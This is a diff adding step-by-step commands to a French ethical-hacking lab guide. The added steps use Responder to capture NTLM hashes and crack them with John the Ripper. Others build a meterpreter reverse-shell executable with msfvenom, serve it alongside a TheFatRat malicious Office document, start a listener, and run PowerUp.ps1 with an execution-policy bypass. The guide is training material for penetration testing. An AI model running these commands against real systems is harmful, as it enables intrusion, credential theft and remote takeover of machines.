@@ -34,7 +34,18 @@ LLMNR (Link Local Multicast Name Resolution) et NBT-NS (NetBIOS Name Service) so
 Le répondeur est un empoisonneur LLMNR, NBT-NS et MDNS. Il répond aux requêtes NBT-NS (NetBIOS Name Service) spécifiques en fonction de leur suffixe de nom. Par défaut, l'outil répond uniquement à une demande de service de serveur de fichiers, qui est pour SMB.
 
 Ici, nous utiliserons l'outil Responder pour extraire des informations telles que la version du système d'exploitation du système cible, la version du client, l'adresse IP du client NTLM et le hachage du nom d'utilisateur et du mot de passe NTLM. 
+* type cd Responder and press Enter to navigate to the Responder tool folder.
 
+* Type chmod +x ./Responder.py and press Enter to grant permissions to the script. 
+
+* Type sudo ./Responder.py -I eth0 and press Enter.
+
+* aller sur la machine cible et lancer ctrl+r et lancer le repertoire partager ctf-tools
+![image](https://user-images.githubusercontent.com/66558590/170921749-c5d2830b-4e17-4727-8798-c583a24ed9ae.png)
+
+* By default, Responder stores the logs in Home/Responder/logs. Navigate to the same location and double-click the SMB-NTLMv2-SSP-10.10.10.10.txt file.
+
+* After completing the installation of John the Ripper, type sudo john /home/ubuntu/Responder/logs/[Log File Name.txt] and press Enter.
 https://github.com/SpiderLabs/Responder
 
 ### Tâche 2 : Auditer les mots de passe du système à l'aide de L0phtCrack 
@@ -43,6 +54,19 @@ L0phtCrack est un outil conçu pour auditer les mots de passe et récupérer des
 Dans cet atelier, en tant que hacker éthique ou testeur d'intrusion, vous exécuterez l'outil L0phtCrack en fournissant à l'administrateur de la machine distante des identifiants d'utilisateur. Les mots de passe des comptes d'utilisateurs qui sont piratés en peu de temps sont faibles, ce qui signifie que vous devez prendre certaines mesures pour les renforcer.
 
 Ici, nous allons auditer les mots de passe du système à l'aide de L0phtCrack. 
+![image](https://user-images.githubusercontent.com/66558590/170922009-bd6ad7bd-4a9c-4b8a-967d-cd3dd2b5bd55.png)
+![image](https://user-images.githubusercontent.com/66558590/170922034-ba64eb0b-649e-4d14-9721-1087ae1883e8.png)
+![image](https://user-images.githubusercontent.com/66558590/170922056-3a334fb4-7129-4d75-9cee-4a30ec124e0e.png)
+![image](https://user-images.githubusercontent.com/66558590/170922087-40fcb5c7-ad9e-4609-8557-f6534dc3d09e.png)
+![image](https://user-images.githubusercontent.com/66558590/170922102-f7bfccf0-549b-41a3-899c-a0e88e4f4616.png)
+![image](https://user-images.githubusercontent.com/66558590/170922121-841e7f8a-9b23-480d-b13e-c7e061248dde.png)
+![image](https://user-images.githubusercontent.com/66558590/170922140-de4f2169-be47-4ca3-95a8-942e591e6040.png)
+![image](https://user-images.githubusercontent.com/66558590/170922210-726c6a3d-ffbe-4fdb-9809-fb8a9babb8c4.png)
+![image](https://user-images.githubusercontent.com/66558590/170922219-d853add3-9f6f-4511-8af0-671145256ead.png)
+![image](https://user-images.githubusercontent.com/66558590/170922237-37ee08a7-4263-40b6-badc-09ea8fa5adcb.png)
+![image](https://user-images.githubusercontent.com/66558590/170922252-df881745-76c8-41a3-ac59-a9680f48a975.png)
+![image](https://user-images.githubusercontent.com/66558590/170922264-bb5318d8-a441-4759-9630-1c4735d84898.png)
+![image](https://user-images.githubusercontent.com/66558590/170922285-6376871e-b566-4cff-b7b8-a46885349674.png)
 
 https://l0phtcrack.gitlab.io/
 
@@ -64,11 +88,66 @@ Ici, nous verrons comment les attaquants peuvent exploiter les vulnérabilités 
 
 `msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -f exe LHOST=[adresse IP de la machine hôte] LPORT=444 -o /root/Desktop/Test.exe`
 
+`Type mkdir /var/www/html/share and press Enter to create a shared folder`
+
+`Type chmod -R 755 /var/www/html/share and press Enter`
+
+`Type chown -R www-data:www-data /var/www/html/share and press Enter`
+`Copy the malicious file to the shared location by typing cp /root/Desktop/Test.exe /var/www/html/share and pressing Enter`
+
+`type service apache2 start and press Enter.`
+
+`Type msfconsole and press Enter`
+
+`type use exploit/multi/handler and press Enter.`
+
+`Type set payload windows/meterpreter/reverse_tcp and press Enter`
+
+`Type set LHOST 10.10.10.13 and press Enter`
+
+`Type set LPORT 444 and press Enter`
+
+`type exploit and press Enter to start the listener.`
+![image](https://user-images.githubusercontent.com/66558590/170922734-a23b9d9a-edc4-4e9c-a5f0-28f0124a8d2b.png)
+![image](https://user-images.githubusercontent.com/66558590/170922757-098069f1-1c72-4eb9-8e88-523cdca87d6e.png)
+https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1 
+`Now, type upload /root/PowerSploit/Privesc/PowerUp.ps1 PowerUp.ps1 and press Enter. This command uploads the PowerSploit file (PowerUp.ps1) to the target system’s present working directory.`
+
+PowerUp.ps1 is a program that enables a user to perform quick checks against a Windows machine for any privilege escalation opportunities. It utilizes various service abuse checks, .dll hijacking opportunities, registry checks, etc. to enumerate common elevation methods for a target system.
+
+![image](https://user-images.githubusercontent.com/66558590/170922898-a5669286-50ff-4a1a-9d9c-f50f4e4ee5cd.png)
+![image](https://user-images.githubusercontent.com/66558590/170922924-2868bacc-2317-480c-8a84-249c02aeff57.png)
+`Type powershell -ExecutionPolicy Bypass -Command “. .\PowerUp.ps1;Invoke-AllChecks” and press Enter to run the PowerUp.ps1 file.`
+
+![image](https://user-images.githubusercontent.com/66558590/170922976-3f334148-47cb-42e3-b1d7-a72fbe0b34a8.png)
+`Now, type exit and press Enter to revert to the Meterpreter session.`
+
+`Now, exploit VNC vulnerability to gain remote access to the Windows 10 machine. To do so, type run vnc and press Enter.`
+
+![image](https://user-images.githubusercontent.com/66558590/170923070-92bea4dc-54ed-4fed-b6f8-0d3e4f6a91c9.png)
+
 ### Tâche 5 : Accéder à un système distant à l'aide d'Armitage
 
 Armitage est un outil de collaboration d'équipe rouge scriptable pour Metasploit qui visualise les cibles, recommande des exploits et expose les fonctionnalités avancées de post-exploitation dans le cadre. À l'aide de cet outil, vous pouvez créer des sessions, partager des hôtes, capturer des données, télécharger des fichiers, communiquer via un journal des événements partagé et exécuter des bots pour automatiser les tâches de test d'intrusion.
 
 Ici, nous utiliserons l'outil Armitage pour accéder à la machine cible distante. 
+![image](https://user-images.githubusercontent.com/66558590/170923153-b3b135ae-2578-4a0c-a871-8ba78a00d1e5.png)
+![image](https://user-images.githubusercontent.com/66558590/170923179-66ec40e9-ae9d-4cb1-b0cc-bd86f8cfe86b.png)
+![image](https://user-images.githubusercontent.com/66558590/170923190-3bc1459a-ff87-4cd1-bcf4-29943525d24c.png)
+![image](https://user-images.githubusercontent.com/66558590/170923236-7a91be18-1978-4bfb-bc12-b912371c8157.png)
+![image](https://user-images.githubusercontent.com/66558590/170923249-f2272cf1-03a8-4032-a747-c5410da67d3e.png)
+![image](https://user-images.githubusercontent.com/66558590/170923265-ae3cccea-cfb6-4b39-8538-adf34417f6d0.png)
+![image](https://user-images.githubusercontent.com/66558590/170923281-d0fd5056-a240-49fb-a2b0-325c4e8b9fb7.png)
+![image](https://user-images.githubusercontent.com/66558590/170923295-376395d9-0ace-4ac5-a27c-ccd4ccffb06d.png)
+![image](https://user-images.githubusercontent.com/66558590/170923325-0d475a73-1b5d-4b96-9b08-afe91c462182.png)
+![image](https://user-images.githubusercontent.com/66558590/170923338-59741591-f959-4b2e-afc9-fe2faa4954e4.png)
+![image](https://user-images.githubusercontent.com/66558590/170923366-878e6c03-dc0b-4a55-8354-bacb6d3d4c9f.png)
+![image](https://user-images.githubusercontent.com/66558590/170923387-34cf8ac6-8468-48db-af40-a3bd22c5a78e.png)
+![image](https://user-images.githubusercontent.com/66558590/170923400-b7f89a08-1fb7-464f-8e1a-b7779bff83e6.png)
+![image](https://user-images.githubusercontent.com/66558590/170923418-83878338-01b6-4638-8f85-104baf3957dd.png)
+![image](https://user-images.githubusercontent.com/66558590/170923433-be255da2-2de4-40af-a1c1-7a1605745683.png)
+![image](https://user-images.githubusercontent.com/66558590/170923453-4a098a3b-3c10-46fd-a65b-268660a63a14.png)
+![image](https://user-images.githubusercontent.com/66558590/170923472-e8084e26-4692-4e3b-918b-e996e5cc861d.png)
 
 ### Tâche 6 : pirater une machine Windows avec un document Office malveillant à l'aide de TheFatRat 
 L'ingénierie sociale est l'une des attaques les plus utilisées par les pirates. Comme le suggèrent les tendances récentes, de nombreuses grandes organisations sont victimes de ce vecteur d'attaque. Les attaquants incitent un employé d'un lieu de travail à cliquer sur des liens dans un document d'apparence légitime, qui s'avère malveillant et peut même échapper aux programmes antivirus.
@@ -77,6 +156,29 @@ TheFatRat est un outil d'exploitation qui compile les logiciels malveillants ave
 
 Ici, nous allons utiliser TheFatRat pour pirater la machine Windows avec un document bureautique malveillant. 
 https://github.com/screetsec/TheFatRat
+![image](https://user-images.githubusercontent.com/66558590/170923579-ad83d6e6-bdee-4f65-8f17-601f53b756af.png)
+![image](https://user-images.githubusercontent.com/66558590/170923597-305feba9-b0b5-4d24-ad82-7646f1b2bdc8.png)
+![image](https://user-images.githubusercontent.com/66558590/170923629-6b68fab4-3932-474e-905b-6bf9aa0255a2.png)
+![image](https://user-images.githubusercontent.com/66558590/170923657-f4d04311-7d6f-46be-8dfd-5adc6b735b02.png)
+![image](https://user-images.githubusercontent.com/66558590/170923676-3e752607-d8c4-4448-b20c-ca47253e1027.png)
+![image](https://user-images.githubusercontent.com/66558590/170923701-e901912d-5ee7-4210-9b93-3d67cac7348e.png)
+![image](https://user-images.githubusercontent.com/66558590/170923741-8b721b26-7f02-4cdf-9e20-de7a5fc9faec.png)
+![image](https://user-images.githubusercontent.com/66558590/170923763-624fb4ba-3abc-46af-a59f-e23221dfc7a5.png)
+![image](https://user-images.githubusercontent.com/66558590/170923779-c97a8698-3672-4936-a314-02695f0f8f5d.png)
+![image](https://user-images.githubusercontent.com/66558590/170923794-3c5df069-d8d8-4d2c-b9b1-853da18ba221.png)
+![image](https://user-images.githubusercontent.com/66558590/170923841-c80cdab2-b3a1-4604-b45d-5d47908119a2.png)
+![image](https://user-images.githubusercontent.com/66558590/170923875-43e18bc9-148e-4ab8-ba27-4214cc166e70.png)
+![image](https://user-images.githubusercontent.com/66558590/170923935-6c6a4428-dc15-49b5-b84e-05fd3f522589.png)
+![image](https://user-images.githubusercontent.com/66558590/170923970-a3885d7a-8d86-4753-b9ae-81578da30337.png)
+![image](https://user-images.githubusercontent.com/66558590/170924002-7f959775-bfec-4633-9f42-3804f5937e18.png)
+![image](https://user-images.githubusercontent.com/66558590/170924050-63012ed4-8077-4882-9229-0f107440a74c.png)
+`Type cp /root/Fatrat_Generated/BadDoc.docm /var/www/html/share`
+
+`In the Terminal window, launch Metasploit by typing msfconsole and pressing Enter. `
+
+![image](https://user-images.githubusercontent.com/66558590/170924226-f84540bf-289c-4070-a489-adb1b21d5d51.png)
+![image](https://user-images.githubusercontent.com/66558590/170924251-8a0729e0-cbcf-427b-b73a-718b9c82c228.png)
+![image](https://user-images.githubusercontent.com/66558590/170924287-f3ce8885-28a5-4e02-8a8c-e0f6bf8f5b63.png)
 
 ### Tâche 7 : effectuer une attaque par débordement de la mémoire tampon pour accéder à un système distant
 
